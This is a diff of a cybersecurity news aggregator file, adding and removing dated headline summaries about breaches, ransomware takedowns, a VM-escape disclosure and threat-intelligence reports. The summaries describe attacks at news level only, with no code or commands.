 Volexity has assessed with medium confidence that StormBamboo is part of a larger organization that contains multiple, distinct working groups, resulting in consistent yet distinct tradecraft and intrusion sets.
 
 "StormBamboo aims to run a consistently high number of phishing campaigns at once while dedicating extra effort to specific, targeted operations against hardened targets," the company said. "The HEADACHE and Sliver activity discussed in this blog falls into the former category."
-
-### [Terra Sentinel Secures 2nd Runner-Up at Smart India Hackathon 2026 With AI-Powered Underground Mining Safety Architecture + Video](https://news.google.com/rss/articles/CBMiO0FVX3lxTE1DNWswdWEtSm42VExRZFVpZVhRcU1xdHNxM29nR0MwZzJfZl8tQ1FFeUthaWtjY1hFWWp3?oc=5)
-2026-12-13 · Google News: Alert Logic · Microsoft Security
 
 ### [EVE Online data breach exposes players’ real-world identities](https://databreaches.net/2026/12/12/eve-online-data-breach-exposes-players-real-world-identities/)
 2026-12-13 · Databreaches.net
@@ -49587,9 +49332,6 @@ Explore the complete Digital.ai 2026 Application Security Threat Report!
 
 Sponsored and written by Digital.ai.
 
-### [Deloitte sells cybersecurity advice, yet hackers got into its own payroll records. 5 questions every worke](https://news.google.com/rss/articles/CBMinwJBVV95cUxQLXpRMkFMY3hOYk1BbUc3a3JoNk4xQmpoQk5lb283ZTNEb2cxWDRFb01yRnNqa29teGg1MVVMZktDTWRuT2dLS2FzSng1Y05xcmtGVllEb2g3NTdTNHdwYk9jLVBVWms2aTZLaTc5c1pfX2hGR1IzWS1TUHlfVGlxbFVNc1g2d1p2MVFkNE12Rnp2UFpJZXNRX1ZIallMbEVNbUUza0tIMHRuMUZmU1BBRmIydk1iaThXejRENnVVbTFnVkNFbTRHMWxlWm5VVU40ODBWRFZ4dzRNMm4xU09NTUJaUjhqeVpSdXE2RW5ia2dzOHQzbEFYaGxPYTZLckFMMV80RlNLcDNtRU9kOXlaMnhuLWtXLVNZT1hOS3JHSdIBpAJBVV95cUxPcVcxcFRWczd6ajhEQlZrd3RTVjhDVVBmaU9DMkx6MHN6SGNEVFpIUlJUMVVuRmdLbzB3STlIM2h3RXpCbnhSZi1rU2lJMVcweW1ldWp3M3hSWmdmWllGbl9RWTF5UjVuMkdYbExoRzY2bVB1QmNuS3plY1lrQzhTZHI0ZnVrZ29NT0dBMHpiZnlRVUlfcTlSNGZ2YThBMHN3MlRGVlBtOFZOMmU1eUIwc19lSWRDNjQ3VzBPWHhBaWRWUVF0SHgtX2RUWFNQWjlNYXJUYURZMndIS1lOdHo2bEZrRUFuNWhraXVHR3VwUklWd1VmcGhBamZjU0lEVU5KdVBwN3E0MzBTcnZyZmptM040enBfRU9vUXhZQWljeWxPeDQ5?oc=5)
-2026-12-12 · Google News: Deloitte · Deloitte
-
 ### [HashiCorp Confirms HCP Terraform Breach Impacted Customers as Service Remains Offline](https://thehackernews.com/2026/12/hashicorp-confirms-hcp-terraform-breach.html)
 2026-12-12 · The Hacker News
 
@@ -49712,9 +49454,6 @@ Pierluigi Paganini
 2026-12-12 · Google News: Deloitte · Deloitte
 
 ### [Deloitte Discloses Cyberattack on US Employee Payroll Records](https://news.google.com/rss/articles/CBMiekFVX3lxTE13cThvMFJubUl2dlN4MDg4bnV2NkZTczFYNElQajNpZVpwbGNQUFpIZFN3YmZTVHl6RU9MZEs2NWFUNEpkM2hlblNibFR5V2xFR3F5UHJXWFFTM05zcnliQkxoNHBXdzFQRy1BR2thQWo0aE1FQTVqS3F3?oc=5)
-2026-12-12 · Google News: Deloitte · Deloitte
-
-### [Deloitte says US employee payroll data affected by cybersecurity incident By Reuters](https://news.google.com/rss/articles/CBMiygFBVV95cUxNUXlzQ2d1RmRodENKVEx1ZXJ5UV9ma3YybDhCTlVGVG9WYkh2RTBuRWk2MnREbTNvelVEYTg4WExQQTRsNVh4d1BFYW91UDFyci10UW12S3NKZ3FMaURwbmI1SEFydm5mSEpsRlJMcXdtUFJqY09HYlhOMUdZN0VCQ1JNem5nVDRmbElyQzN6Vjk3TVFEMlpTa21WNTRrS0NDU1J6Y0pYYWlZeTNyZC01MlhabF83NXZMbk96NDZGbkNldm5CYW1ib0N3?oc=5)
 2026-12-12 · Google News: Deloitte · Deloitte
 
 ### [Deloitte reports cybersecurity breach involving US employee payroll data](https://news.google.com/rss/articles/CBMi2AFBVV95cUxOVW01OWRScm1zR2JuNGZaaWVEbDhvZUVkWUJhWUtaWkdFTjNVbXdjdmZ0aEgwVXR4MWNFZld4N3lHZ0dtY01UcHZOUHR6bHh0REJDTEE3VXZac282Y0VZM2RuZ1BWVWRjVTVjVjAzWHRaODBpVllrdlpRNVBvY2NoeXRpdFN4NmFjQVRWUlU5c1NmMVdncG5nT1Q2TXd6YlpjV1JjdDVucm9hYmd5bzFfUGVRVWp4RV91QVN6STJQN3MwZjVfRHNDNXYyR3ZZcFNPazZhanFkeDfSAdgBQVVfeXFMTlVtNTlkUnJtc0dibjRmWmllRGw4b2VFZFlCYVlLWlpHRU4zVW13Y3ZmdGhIMFV0eDFjRWZXeDd5R2dHbWNNVHB2TlB0emx4dERCQ0xBN1V2WnNvNmNFWTNkbmdQVlVkY1U1Y1YwM1h0WjgwaVZZa3ZaUTVQb2NjaHl0aXRTeDZhY0FUVlJVOXNTZjFXZ3BuZ09UNk13emJaY1dSY3Q1bnJvYWJneW8xX1BlUVVqeEVfdUFTekkyUDdzMGY1X0RzQzV2Mkd2WXBTT2s2YWpxZHg3?oc=5)
@@ -50233,75 +49972,6 @@ Nestlé confirms cyberattack impacting customer, partner data
 > Dan Bauman reports: Teachers in the Rockwood School District say thieves have hacked into their Anthem health savings accounts and stolen thousands of dollars, and they say the...
 
 Dan Bauman reports: Teachers in the Rockwood School District say thieves have hacked into their Anthem health savings accounts and stolen thousands of dollars, and they say the insurance giant has bungled its response to the breach. The Rockwood National Education Association, which represents Rockwood teachers, said its members reported losses of hundreds to thousands...
-
-### [Operation Checkmate Disrupts Chaos Ransomware Network Linked to 670 Victims](https://securityaffairs.com/205293/cyber-crime/operation-checkmate-disrupts-chaos-ransomware-network-linked-to-670-victims.html)
-2026-12-11 · Security Affairs
-
-> In these cases, attackers may contact customers and business partners to pressure the victim, threaten additional parties or launch distributed denial-of-service (DDoS) attacks...
-
-Authorities in Ukraine and Europe dismantled the Chaos ransomware network, linked to 670 victims and over $500 million in ransom demands.
-
-An international law enforcement operation, named Operation Checkmate, has disrupted the infrastructure of the Chaos ransomware group. The cybercrime operation is linked to more than 670 victims worldwide and ransom demands exceeding $500 million. Authorities in Germany and Ukraine worked with law enforcement agencies in several countries to seize the group’s dark web leak and extortion sites and arrest four suspected members in Ukraine.
-
-“The Lower Saxony Central Cybercrime Unit (ZCN) of the Office of the Public Prosecutor General in Oldenburg, together with the Lower Saxony State Criminal Police Office (LKA) and international law enforcement partners, has shut down the technical infrastructure of the Chaos ransomware group.” reads the joint press release from the Central Office for Cybercrime Lower Saxony (ZCN) of the Oldenburg Public Prosecutor’s Office and the State Criminal Police Office (LKA) of Lower Saxony. “Investigators identified several Onion domains, special web addresses on the Tor network, that the group used to operate its leak and extortion websites. Under a seizure order obtained by the ZCN, the Lower Saxony LKA took control of these domains and shut down the suspects’ services. Visitors to the websites now see seizure notices displayed by law enforcement agencies.”
-
-The Central Office for Cybercrime Lower Saxony (ZCN) and the State Criminal Police Office of Lower Saxony (LKA) coordinated the operation, in cooperation with Europol, the FBI, US Homeland Security Investigations and law enforcement agencies in France, Poland and Ukraine. German authorities announced the results on December 8, following an international operation conducted in November 2026.
-
-The investigation also uncovered the financial scale of the criminal operation. According to Ukraine’s Prosecutor General’s Office, at least 28 companies paid the criminals more than $40.5 million in ransom. The broader investigation identified at least 27 members of the criminal organization from several countries, including Ukraine, Kazakhstan and Russia, while the wider network associated with it includes more than 60 individuals operating across eight jurisdictions.
-
-“Cybercrime knows no borders. Like the criminals themselves, law enforcement agencies must work closely together, act quickly and cooperate across national borders. This success shows what international cooperation can achieve.” said Carsten Rosengarten, Senior Public Prosecutor and Head of the ZCN.
-
-The disruption of Chaos is the latest stage in a long-running investigation into a ransomware operation that repeatedly changed its name and infrastructure.
-
-According to German investigators, the same criminal group previously operated under the names Royal and BlackSuit. Its infrastructure was first disrupted in an international operation on July 24, 2025, when authorities took four central servers offline, seized nine domains on the clear and dark web, and froze or confiscated nearly $900,000.
-
-“Anyone who believes they can simply continue operating under a new name after their infrastructure has been taken down underestimates our investigators. We never lost sight of the group after BlackSuit, and we have now deprived it of its infrastructure under the Chaos name as well. Together with our partners in Europe, the United States and Ukraine, we are maintaining pressure on the suspects. I strongly urge companies to report cyberattacks. Every report helps us uncover these networks,” said Thorsten Massinger, President of the Lower Saxony State Criminal Police Office.
-
-The criminals had already started operating under the Chaos name, which first appeared in February or March 2025. Investigators had identified and monitored the group’s new infrastructure before the BlackSuit takedown, allowing them to continue tracking its activities after the first disruption.
-
-German authorities had already taken action against the group’s new operation in April 2026, seizing its dark web leak and extortion websites. A second international operation in November targeted additional Onion domains hosted on the Tor network. Investigators obtained seizure orders and took control of the domains used by the criminals to publish stolen data and pressure victims into paying.
-
-Visitors to the seized websites now see law enforcement notices instead of the group’s extortion pages. Investigators also identified at least three additional suspects who have not yet been arrested.
-
-The scale of the operation is significant. German authorities attribute more than 670 victims worldwide to the group, including 40 organizations in Germany. They estimate that the criminals caused approximately $370 million in losses and issued ransom demands exceeding $500 million. The investigation remains open.
-
-The international operation also involved Ukrainian cyber police, which conducted searches across the country and arrested four suspected members of the criminal organization, aged between 24 and 34.
-
-The Ukrainian Prosecutor General’s Office published further details about the investigation on November 18, following cooperation with the FBI. According to the Ukrainian authorities, investigators identified at least 27 individuals belonging to the organization and a wider network of more than 60 people, including former members of the Conti ransomware group.
-
-The two official announcements report slightly different figures for the searches conducted in Ukraine. The Ukrainian announcement cited 66 simultaneous searches in Kyiv and 11 regions, while the German authorities’ December statement reported 70 searches.
-
-Investigators seized computers, mobile phones, bank cards, nearly $370,000 in cash and approximately €20,000. Ukrainian authorities have formally notified four key suspects of suspicion of participating in a criminal organization and interfering with information systems without authorization. They have been placed in pre-trial detention and could face up to 15 years in prison if convicted.
-
-The Ukrainian investigation also identified at least 28 companies that had transferred more than $40.5 million to the criminals. These payments represent money already received by the attackers, while authorities are still assessing the full financial damage.
-
-One documented attack involved an American company from which the criminals stole 1.4 terabytes of data. They initially demanded $10 million to restore access and prevent the disclosure of the stolen information, but eventually received $5 million after negotiations.
-
-The sectors targeted by the organization included oil and gas, pharmaceuticals, manufacturing, logistics and financial services. Critical infrastructure operators were also among the victims.
-
-The investigation provides useful insight into how the criminals breached corporate networks. Rather than relying exclusively on technical vulnerabilities, they frequently impersonated IT support personnel to manipulate employees into providing access to internal systems.
-
-The attackers contacted employees, pretending to offer technical assistance, and persuaded them to disclose login credentials or install remote access software. Once inside corporate networks, they could move through the victim’s systems and reach sensitive information.
-
-One particularly concerning element was the use of artificial intelligence to automate fraudulent phone calls. According to Ukraine’s National Police, the criminals developed a platform that generated AI-based voice messages and helped them conduct calls while impersonating legitimate IT support staff.
-
-This approach allowed the group to scale social engineering operations and make fraudulent requests more convincing. It also shows how attackers can use AI to improve well-established techniques rather than relying on entirely new attack methods.
-
-After gaining access, the criminals stole confidential information, encrypted files and disrupted business operations. They then demanded ransom payments in cryptocurrency, threatening to publish the stolen data if victims refused to pay.
-
-This is known as double extortion. The attackers don’t rely only on encryption to pressure victims into paying. They also use stolen information as leverage, creating a separate risk of data exposure even when an organization can restore its systems from backups.
-
-Some ransomware operations take this pressure further through triple extortion. In these cases, attackers may contact customers and business partners to pressure the victim, threaten additional parties or launch distributed denial-of-service (DDoS) attacks to disrupt the organization’s online services.
-
-The Chaos investigation highlights how ransomware groups combine social engineering, credential theft, data exfiltration and encryption to maximize pressure on their victims. It also shows why taking down a group’s infrastructure doesn’t necessarily mean that every individual involved has been identified or arrested.
-
-The German authorities say the investigation is continuing, while Ukrainian investigators are working to identify other members of the network and establish their roles in the attacks. The identification of additional suspects suggests that the operation reached beyond the four individuals currently in custody.
-
-Follow me on Twitter: @securityaffairs and Facebook and Mastodon
-
-Pierluigi Paganini
-
-(SecurityAffairs – hacking, Chaos Ransomware)
 
 ### [Delta Airlines Data Breach: Examining the Data Tranche; What We Know So Far](https://databreaches.net/2026/12/11/delta-airlines-data-breach-examining-the-data-tranche-what-we-know-so-far/)
 2026-12-11 · Databreaches.net
@@ -52016,6 +51686,9 @@ Existing LLM-based higher-order detection rules offer another way to correlate a
 
 The detection rule is available in the Elastic detection rules repository, Multiple Elastic Defend Alerts from an Agentic Attack and the response workflow Isolate Host on Agentic Attack Alerts is in the Elastic workflows repository.
 
+### [AI hacked my toaster! How to protect yourself against the latest wave of security breaches](https://news.google.com/rss/articles/CBMib0FVX3lxTE5WYURnTEtoTVBfNURPM2czdlRNRGlnWUdjVkZua2IxWUNJQnZ3aUxIRTRaY0U1TTRuNlhLWGI2RGtBbGhFbHlLM0dpYTJVOVl6cUdZcmdEa2lBaEtIdWluLVpXdERkWUI5UWYyVzZ6aw?oc=5)
+2026-12-11 · Google News: Optiv · Optiv
+
 ### [GitHub says hackers breached 4,300 internal repos in May incident](https://www.bleepingcomputer.com/news/security/github-says-hackers-breached-4-300-internal-repos-in-may-incident/)
 2026-12-11 · Bleeping Computer
 
@@ -52331,78 +52004,6 @@ This experiment showed one thing: investigation is becoming more important than 
 
 As the work went on, we realized that how well the SOC and Data Science teams work together has a direct impact on the results of the experiment. Sharing feedback and looking for ways to optimize together are mutually beneficial ways to collaborate. When we build shared processes across teams and understand how each team works, we get better results and find original solutions. This helps us improve the quality of our products.
 
-### [Intel’s Etherscape Attack Turns Network Cards Into a VM Escape Route](https://www.securityweek.com/intels-etherscape-attack-turns-network-cards-into-a-vm-escape-route/)
-2026-12-11 · SecurityWeek
-
-> Intel on Thursday detailed an attack method called Etherscape that lets a malicious cloud tenant take control of a physical server from an unprivileged virtual machine (VM) by...
-
-Intel on Thursday detailed an attack method called Etherscape that lets a malicious cloud tenant take control of a physical server from an unprivileged virtual machine (VM) by exploiting vulnerabilities in network card drivers.
-
-Intel’s INT31 security research team presented the findings on Thursday at the Black Hat Europe cybersecurity conference in London.
-
-The Etherscape research focuses on hardware acceleration technologies cloud providers use to improve performance by giving VMs direct access to hardware resources.
-
-Specifically, the attack targets single root I/O virtualization (SR-IOV), a technology that splits a physical network card into multiple virtual functions that can be assigned directly to individual VMs.
-
-While VMs can access hardware directly, a driver running on the host handles management requests. Intel’s researchers demonstrated that an attacker could exploit weaknesses in this driver by sending specially crafted commands through a virtual network interface.
-
-“The INT31 team demonstrated a practical, hypervisor-agnostic VM escape,” Intel said.
-
-Advertisement. Scroll to continue reading.
-
-The attacker can bypass several security mechanisms and execute arbitrary code with host kernel privileges, potentially gaining access to the data of other cloud customers using the same server.
-
-A subsequent search for similar vulnerabilities uncovered more than 25 flaws rated high or critical severity.
-
-Intel said it worked with industry partners to implement patches and mitigations ahead of public disclosure. CVE-2024-23497, a vulnerability referenced in the Etherscape research that affects the Linux driver for Intel 800 Series Ethernet products, was patched in August 2024.
-
-The tech giant noted, “The attack surface also extends to other hardware assisted accelerators.”
-
-The findings are particularly relevant as cloud infrastructure increasingly relies on specialized hardware, including GPUs and data processing units (DPUs).
-
-Intel is releasing an open source fuzzing tool to help other vendors identify vulnerabilities in drivers used to manage virtualized accelerators.
-
-### [VERIMORPH AI security framework aims to make stolen credentials worthless in minutes](https://www.helpnetsecurity.com/2026/12/11/verimorph-ai-security-framework-stolen-api-keys/)
-2026-12-11 · Help Net Security
-
-> Stolen passwords and API keys would expire within minutes during an attack under VERIMORPH, a proposed security framework that shortens the life of secrets as the threat level...
-
-Stolen passwords and API keys would expire within minutes during an attack under VERIMORPH, a proposed security framework that shortens the life of secrets as the threat level climbs.
-
-VERIMORPH architecture (Source: Research paper)
-
-“A secret that never changes gives the attacker unlimited time; a system that reacts only after an alert gives the attacker a head start,” wrote Dr. Isuru Senarath, CEO of Cameron Digital University (CDU Global), who designed VERIMORPH.
-
-Keys that stay valid for months
-
-Passwords, API keys and other secrets end up in source code, configuration files, logs, chat messages and AI prompts, and “a leaked key often stays valid for months, because rotating it by hand is slow and risky,” the paper noted. Attackers use AI tools to test stolen credentials “far faster than human defenders can react.”
-
-Senarath conceded that secret managers already issue short-lived credentials and cloud platforms rotate keys automatically. “What they lack is a feedback loop.”
-
-VERIMORPH would add that loop through an AI monitor that scores risk from signals such as unusual logins, spikes in failed requests and fresh threat intelligence. The higher the score, the shorter the life of each new secret and the narrower the privileges attached to it. If the monitor’s signals go missing or look tampered with, the system assumes the worst and tightens up.
-
-High-value keys would be split into shares and kept in separate stores, so breaking into one store wouldn’t yield a usable key. Honeytokens, fake credentials hidden in code and databases, would act as tripwires, and any use of one is “a near-certain sign of intrusion.”
-
-Signing keys for software releases would get the same treatment, so “a stolen signing key therefore expires before it can be used to push malicious code at scale.” Encryption algorithms could be swapped out, letting organizations move to NIST’s post-quantum standards ML-KEM and ML-DSA without rewriting their applications.
-
-From 24 hours to 3.6 minutes
-
-Senarath’s model, the Veritrae Formula, estimates the odds that a thief uses a stolen secret before it expires. In one worked example, a secret rotated daily is used successfully 93.1% of the time. At a risk score of 1.0, VERIMORPH would cut a secret’s life to about 3.6 minutes and the attacker’s success rate to 1.8%.
-
-The parameters behind those numbers were “chosen to show the shape of the model, not measured,” he cautioned. “These are model predictions, not results.”
-
-A prototype on GitHub
-
-The paper itself stated that “the framework has not yet been implemented, and no experimental results are reported here.” CDU, however, says it has put a working prototype on GitHub under the MIT licence.
-
-According to the university, the prototype’s measured attack success matched the formula’s prediction in 4,000 simulated thefts at each of 11 risk levels, though those results “come from simulations under the paper’s attacker model.” A live red-team test with independent security experts is planned next.
-
-Where it could fail
-
-“The AI monitor can be wrong,” Senarath admitted. False alarms would cut lifetimes for no reason and could disrupt users, missed attacks would leave secrets valid for too long, and attackers may try to poison the model. Very short lifetimes strain key services and risk outages, and “some attacks complete in seconds, faster than any practical rotation.” A compromised root of trust or an insider with legitimate access could defeat the framework.
-
-“AI is becoming as universal as the internet, and our defences cannot afford to stand still,” Senarath added. “VERIMORPH does not claim that any system can be made unhackable. It makes the attacker race a clock that the defender controls. We have published the paper and the code openly because ideas like this become trustworthy only when others test them, and we welcome that scrutiny from researchers everywhere.”
-
 ### [Emperador ransomware: What you need to know](https://www.fortra.com/blog/emperador-ransomware-what-you-need-to-know)
 2026-12-11 · Graham Cluley
 
@@ -52557,115 +52158,6 @@ Invoice emails, especially about overdue invoices, that carry attachments. Turn 
 If the extension is found, removing it is not enough. A companion program installed with it can run commands on the whole computer, so the safest fix is to wipe the device and reset banking passwords from a clean one.
 
 For banks, the advice is to confirm payment details over a second channel and to require strong customer authentication when a customer adds or changes a payee.
-
-### [AI cyberattacks are getting cheaper, and security spending has to change](https://www.helpnetsecurity.com/2026/12/11/eyal-sela-gambit-security-ai-cyberattacks/)
-2026-12-11 · Help Net Security
-
-> In this interview with Help Net Security, Eyal Sela, Director of Threat Intelligence at Gambit Security, explains what changes for security teams as AI makes attacks cheaper and...
-
-In this interview with Help Net Security, Eyal Sela, Director of Threat Intelligence at Gambit Security, explains what changes for security teams as AI makes attacks cheaper and faster. He says defenders should focus on malicious behavior instead of specific tools, rank vulnerabilities by exploitability and business impact, and cut standing privileges.
-
-He also covers how CISOs can talk to boards about risk without hype, why quiet data theft and tampering can do serious damage, and which old habits, like relying on periodic penetration tests, leave organizations exposed to AI-driven attackers.
-
-If attacks get cheaper and faster, which security investments lose value, and which become more important?
-
-Many traditional approaches to security were built around the limitations of human attackers: their time, expertise, patience, and preference for familiar techniques. Those limitations are becoming less relevant.
-
-Investments that rely heavily on predicting specific attacker behaviors may deliver diminishing returns. In our investigations of autonomous AI attacks, we’ve observed the same attacker using substantially different techniques and tooling against different organizations. Defenders should put greater emphasis on detecting underlying malicious behaviors.
-
-Similarly, vulnerability management programs that prioritize primarily by individual vulnerability severity need to evolve. AI agents are particularly effective at chaining seemingly insignificant weaknesses across different technologies.
-
-I would prioritize several areas:
-
-Discover forgotten infrastructure, exposed development environments, and other assets outside the organization’s primary security focus.
-
-Prioritize vulnerabilities based on exploitability, reachable assets, and potential business impact.
-
-Reduce standing privileges, long-lived credentials, and unnecessary connectivity between environments.
-
-Automate investigation and well-understood containment actions to keep pace with increasing attack volumes.
-
-Maintain continuous visibility into infrastructure, business service dependencies, and data exposure, and regularly validate recovery capabilities.
-
-While prevention remains essential, the value of reducing the consequences of successful compromises is growing. Operational resilience is also critical as accelerated patching, migration to post-quantum cryptography, and other necessary infrastructure changes can themselves cause outages.
-
-How should a CISO explain this shift to a board without hype or panic?
-
-I would spend less time explaining what AI can do and more time explaining which business risk assumptions have changed.
-
-Historically, attackers needed a certain level of expertise, resources, and motivation to compromise an organization. AI is lowering those barriers, making even previously unattractive organizations economically viable targets.
-
-The board needs to understand three implications: the business may be attacked more frequently, attackers may progress through its environment more quickly, and defenders may have less time to respond.
-
-CISOs should translate these implications into measurable, business-oriented questions:
-
-How long does it take us to detect and contain a compromise?
-
-Which exposed assets could provide attackers with a path to critical business services or sensitive data?
-
-How much sensitive data could be exposed through the compromise of a single system or identity?
-
-How quickly can we remediate widespread vulnerabilities without unacceptable disruption?
-
-What percentage of our critical business operations can withstand a major compromise?
-
-How long would recovery take, and when did we last validate that?
-
-Demonstrate where the organization’s existing capabilities fall short and what investments would close those gaps.
-
-How should CISOs think about attacks that cause no outage at all but still do serious damage?
-
-An organization can be fully operational and still be severely compromised.
-
-Corporate data has always been a valuable target, but AI is expanding the opportunities to monetize stolen information. In one of our investigations, we observed an attacker using AI to analyze stolen corporate data, assess the victim’s financial capacity, identify sensitive information that could be used as leverage, and develop an extortion strategy.
-
-AI isn’t just helping attackers steal information; it’s helping them extract more value from it. Organizations should revisit their data retention practices, restrict unnecessary access to sensitive information, and monitor unusual bulk data access and exports, even when performed using legitimate credentials.
-
-Data integrity is another major concern. An attacker could modify financial records, manipulate payment instructions, introduce malicious code into deployment pipelines, or compromise the data consumed by internal AI agents. Systems may continue operating normally while producing outcomes the business can no longer trust.
-
-Organizations should maintain independent audit trails of critical changes and transactions, enforce approval requirements for sensitive modifications, and retain trustworthy historical versions of critical data.
-
-CISOs should exercise scenarios where nothing visibly goes offline. Can they determine what information was accessed or modified? Can they independently verify the integrity of critical data and transactions? Can they identify a trustworthy recovery point?
-
-Which conversation should a CISO be having with their CFO or CEO that most aren’t having yet?
-
-Can our current security operating model keep pace with the changing economics of attacks?
-
-As attacking becomes cheaper, simply increasing security headcount or expanding the security stack in proportion to attack volumes is unlikely to be sustainable. CISOs should identify where manual investigation, triage, and remediation create bottlenecks and where automation or AI can demonstrably improve their capacity.
-
-The second part of that conversation is operational risk.
-
-In our research, we’ve witnessed AI agents deleting backups and making configuration changes that caused outages as unintended consequences of pursuing other objectives. At the same time, accelerated vulnerability discovery and exploitation will require organizations to patch faster, more frequently, and at greater scale. Even the measures taken to protect the business can introduce disruption.
-
-CISOs should work with executive leadership to define their Minimum Viable Business: the essential capabilities the organization must maintain to fulfill its fundamental obligations.
-
-Together, they should establish the financial consequences of losing those capabilities, validate whether their infrastructure can meet recovery requirements, and agree in advance on when critical systems can be taken offline for emergency remediation.
-
-The goal should be to build a security operating model that can scale without either disproportionately increasing costs or compromising business continuity.
-
-What habit or assumption do you see in experienced security leaders that holds them back here?
-
-Experienced security leaders have developed considerable intuition about what attackers are likely to do, which assets they are likely to target, and which weaknesses are unlikely to be exploited. That intuition, along with many established security processes, was built through years of dealing with human adversaries.
-
-In our research, we’ve seen AI agents explore unconventional attack paths, adapt to defensive actions, and return to previously compromised organizations through alternative routes.
-
-Security leaders should challenge several established habits:
-
-Relying on periodic penetration tests without continuously reassessing exposure as infrastructure changes.
-
-Operating patching and incident response processes on timelines that assume human-speed attacks.
-
-Dismissing nonproduction environments or lower-severity weaknesses as uninteresting to attackers.
-
-Assessing the security importance of individual assets in isolation.
-
-Treating remediation of the initial entry point as sufficient to close an incident, without investigating alternative access paths or residual exposure.
-
-Planning for isolated incidents rather than repeated or overlapping compromises.
-
-Experience remains invaluable, but the assumptions informing that experience need to evolve. Security programs must increasingly be designed for an environment in which compromises are more frequent, less predictable, and potentially more disruptive.
-
-Sweet Security: Proactive runtime security for cloud and AI
 
 ### [NemesiIIS Malware Upload, (Thu, Dec 10th)](https://isc.sans.edu/diary/rss/33602)
 2026-12-11 · SANS ISC
@@ -53256,9 +52748,6 @@ Recent cyberattacks can fuel follow-on scams long after the breach
 
 A steady stream of cybersecurity headlines over the past few days has included Nestlé investigating a possible cybersecurity incident after two separate extortion groups published claims relating to the company within days of each other, Woolworths taking online services offline while investigating further suspicious activity following its customer-data breach, and LG Energy Solution suspending production across factories globally after detecting an external cyberattack. The groups targeting Nestlé have alleged access to corporate, employee, and customer information, although Nestlé has not confirmed the scale or nature of the claimed data theft.
 
-### [Emperador Ransomware Attack Spills From One Company to Another](https://news.google.com/rss/articles/CBMipAFBVV95cUxPS3puMHU4c3N2amk1VE5kWndpc093cmRaNHUzWkFwMnNBMERscjU2MzF6UG0zOHR6OVNHVUc2M2ZWNmJiay1Nd2ppRElfSjF4THhTTE14TW5vcTc3UDBqSmhTU2FZSy1UcktEZ0FVMXltWUhIaWpyRi1TMUNmakxtSEhJeldna2dvRTZYRHc3bXItR2hoOTlGalNFU2lKZlJpVlpOMg?oc=5)
-2026-12-10 · Google News: Trellix · Trellix
-
 ### [Emperador Ransomware Attack Spills From One Company to Another](https://www.darkreading.com/cyberattacks-data-breaches/emperador-ransomware-attack-one-company-another)
 2026-12-10 · Dark Reading
 
@@ -53669,8 +53158,8 @@ ae69dab74fa773597a49fa1258add8d2: Lattice Node.js wrapper
 
 According to CNET. Read their review →
 
-### [Malicious Customer Complaints Deliver a New RMM Tool and PureHVNC RAT](https://feeds.fortinet.com/~/976502435/0/fortinet/blogs~Malicious-Customer-Complaints-Deliver-a-New-RMM-Tool-and-PureHVNC-RAT)
-2026-12-10 · Fortinet Blog · Fortinet
+### [Malicious Customer Complaints Deliver a New RMM Tool and PureHVNC RAT](https://feeds.fortinet.com/~/976502435/0/fortinet/blog/threat-research~Malicious-Customer-Complaints-Deliver-a-New-RMM-Tool-and-PureHVNC-RAT)
+2026-12-10 · Fortinet Threat Research · Fortinet
 
 > ” FortiMail also integrates with FortiSandbox to analyze suspicious attachments and help protect against known and unknown email threats, including phishing and malware
 
@@ -53726,8 +53215,8 @@ DLL
 
 e4840cb02b11002f67bf6bc72b731916d57376ec435c4c62f4ac5bf7ce3078f7 c592c49c046d89dcbe40d33bea666c6ea2aeba47787be6604f704c1f27b2b86b
 
-### [Malicious Customer Complaints Deliver a New RMM Tool and PureHVNC RAT](https://feeds.fortinet.com/~/976502435/0/fortinet/blog/threat-research~Malicious-Customer-Complaints-Deliver-a-New-RMM-Tool-and-PureHVNC-RAT)
-2026-12-10 · Fortinet Threat Research · Fortinet
+### [Malicious Customer Complaints Deliver a New RMM Tool and PureHVNC RAT](https://feeds.fortinet.com/~/976502435/0/fortinet/blogs~Malicious-Customer-Complaints-Deliver-a-New-RMM-Tool-and-PureHVNC-RAT)
+2026-12-10 · Fortinet Blog · Fortinet
 
 > ” FortiMail also integrates with FortiSandbox to analyze suspicious attachments and help protect against known and unknown email threats, including phishing and malware
 
@@ -54596,621 +54085,6 @@ Use a compromised website to display a fake Cloudflare check that tricks a visit
 Flood GitHub with over 200 fake repositories impersonating popular Windows applications like Rancher Desktop, Slack Enterprise, Webroot, and Avid Media Composer to redirect users to the account's own GitHub Pages site, <account>.github.io, and trick the user into pasting a PowerShell command that downloads malicious payloads from file-installer[.]cc or windows-installer[.]pro.
 
 To counter ClickFix-style attacks, it's essential to train users to reject command-based verification, restrict unapproved scripts and executables, disable the Windows Run dialog (Win+R) where it is not required, only allow approved extensions, and control unauthorized installations and unattended configurations.
-
-### [From Edge Appliances to Fileless Windows Residency: PLUME CASTLE Deploys FLASHHILL Bootkit and COLDSTART Memory-Only Framework](https://cloud.google.com/blog/topics/threat-intelligence/from-edge-appliances-to-fileless-windows-residency-plume-castle-deploys-flashhill-bootkit-and-coldstart-memory-only-framework/)
-2026-12-10 · Google Threat Intel (Mandiant) · SentinelOne
-
-> In addition to exploiting a zero-day vulnerability, PLUME CASTLE’s campaigns are highly persistent; standard patching or rebooting alone will not evict the threat actor once...
-
-Written by: Chris Eastwood, Jayson Frost, John Palmisano, Mike Hunhoff, Mike Stokkel, Nicole JeNaye, Paul Tarter, Tufail Ahmed
-
-Introduction
-
-Between July 2025 and July 2026, Google Threat Intelligence Group (GTIG) and Mandiant Consulting investigated multiple months-long intrusions conducted by a suspected People’s Republic of China (PRC)-nexus cyber espionage cluster PLUME CASTLE (formerly tracked as UNC6851). These operations showcase some of the most technically disciplined, low-footprint espionage tradecraft GTIG has observed from a PRC-nexus actor. In addition to exploiting a zero-day vulnerability, PLUME CASTLE’s campaigns are highly persistent; standard patching or rebooting alone will not evict the threat actor once access is established. Identified intrusions targeted telecommunications, aerospace, and other organizations in North America and Europe. The stealthy tradecraft, long-term access, and theft of data including intellectual property from select targets suggest that the threat group’s primary motivation is intelligence gathering, rather than financially motivated cyber crime.
-
-Rather than relying on off-the-shelf post-exploitation frameworks or disk-resident backdoors, PLUME CASTLE engineered a custom, cross-platform malware ecosystem designed to operate at the FreeBSD bootloader level on Citrix NetScaler perimeter appliances, which means it will evade conventional endpoint detection and response (EDR) controls while surviving system reboots, configuration resets, application patching, and appliance firmware upgrades. On Windows servers, the threat actor operated primarily in volatile process memory, which allowed them to largely evade EDR detection.
-
